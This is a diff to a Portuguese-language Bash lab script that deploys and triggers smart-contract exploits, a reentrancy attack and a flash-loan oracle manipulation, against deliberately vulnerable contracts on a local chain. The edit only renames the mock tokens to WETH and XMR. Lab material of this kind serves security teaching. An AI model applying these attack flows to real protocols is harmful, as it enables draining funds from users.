@@ -39,14 +39,14 @@ cast chain-id --rpc-url "$RPC_URL" >/dev/null 2>&1 || { echo "[erro] a rede nao 
 ATTACKER="$(cast wallet address --private-key "$ATTACKER_KEY")"
 OWNER="$(cast wallet address --private-key "$OWNER_KEY")"
 
-# addr <Contrato> [indice]: endereco no ultimo deploy (MockERC20: 0=LTA, 1=LTB).
+# addr <Contrato> [indice]: endereco no ultimo deploy (MockERC20: 0=WETH, 1=XMR).
 addr() { jq -r --arg n "$1" --argjson i "${2:-0}" '[.transactions[] | select(.transactionType=="CREATE" and .contractName==$n)][$i].contractAddress' "$BROADCAST"; }
 
 [ "$(cast code "$(addr ReentrancyVault)" --rpc-url "$RPC_URL")" != 0x ] || { echo "[erro] contratos nao encontrados na chain (deploy antigo?). Rode o ./lab/lab.sh de novo."; exit 1; }
 
 eth() { printf '%.4f ETH' "$(cast balance "$1" --ether --rpc-url "$RPC_URL")"; }
-tok() { printf '%.2f LTA' "$(cast format-units "$(cast call "$1" 'balanceOf(address)(uint256)' "$2" --rpc-url "$RPC_URL" | awk '{print $1}')" 18)"; }
-pool_liq() { printf '%.2f LTA' "$(cast format-units "$(cast call "$1" 'poolBalance()(uint256)' --rpc-url "$RPC_URL" | awk '{print $1}')" 18)"; }
+tok() { printf '%.2f WETH' "$(cast format-units "$(cast call "$1" 'balanceOf(address)(uint256)' "$2" --rpc-url "$RPC_URL" | awk '{print $1}')" 18)"; }
+pool_liq() { printf '%.2f WETH' "$(cast format-units "$(cast call "$1" 'poolBalance()(uint256)' --rpc-url "$RPC_URL" | awk '{print $1}')" 18)"; }
 
 # signer <chave-privada(66 chars) | endereco(42 chars)> -> flags em SIGNER.
 signer() {
@@ -236,7 +236,7 @@ atk_flash() {
   echo "  Alvo (${KIND[flash]}): $pool"
   echo "  Liquidez do pool ANTES: $(pool_liq "$pool")   | lucro do atacante: $(tok "$tka" "$ATTACKER")"
   atk="$(deploy src/exploits/FlashLoanOracleAttacker.sol:FlashLoanOracleAttacker "$ATTACKER_KEY" 0 "$tka" "$tkb" "$amm" "$lender" "$pool" "$ATTACKER")" || return 0
-  echo "  Atacante (sem capital) pega flash loan de 20000 LTA, manipula a AMM e empresta do pool..."
+  echo "  Atacante (sem capital) pega flash loan de 20000 WETH, manipula a AMM e empresta do pool..."
   send "$ATTACKER_KEY" "$atk" 'attack(uint256)' "$(cast to-wei 20000)" || true
   echo "  Liquidez do pool DEPOIS: $(pool_liq "$pool")   | lucro do atacante: $(tok "$tka" "$ATTACKER")"
 }
@@ -509,7 +509,7 @@ submenu() { # <chave> <titulo> <funcao-de-ataque>
 redeploy() {
   local log a b; log="$(mktemp)"
   forge script script/Deploy.s.sol --rpc-url "$RPC_URL" --private-key "$OWNER_KEY" --broadcast >"$log" 2>&1 || { tail -5 "$log"; return 1; }
-  a="$(grep -o 'TokenA (LTA): *0x[0-9a-fA-F]*' "$log" | grep -o '0x.*')"; b="$(grep -o 'TokenB (LTB): *0x[0-9a-fA-F]*' "$log" | grep -o '0x.*')"
+  a="$(grep -o 'TokenA (WETH): *0x[0-9a-fA-F]*' "$log" | grep -o '0x.*')"; b="$(grep -o 'TokenB (XMR): *0x[0-9a-fA-F]*' "$log" | grep -o '0x.*')"
   TOKEN_A="$a" TOKEN_B="$b" forge script script/DeployProtocol.s.sol --rpc-url "$RPC_URL" --private-key "$OWNER_KEY" --broadcast >"$log" 2>&1 || { tail -5 "$log"; return 1; }
   rm -f "$log"
 }
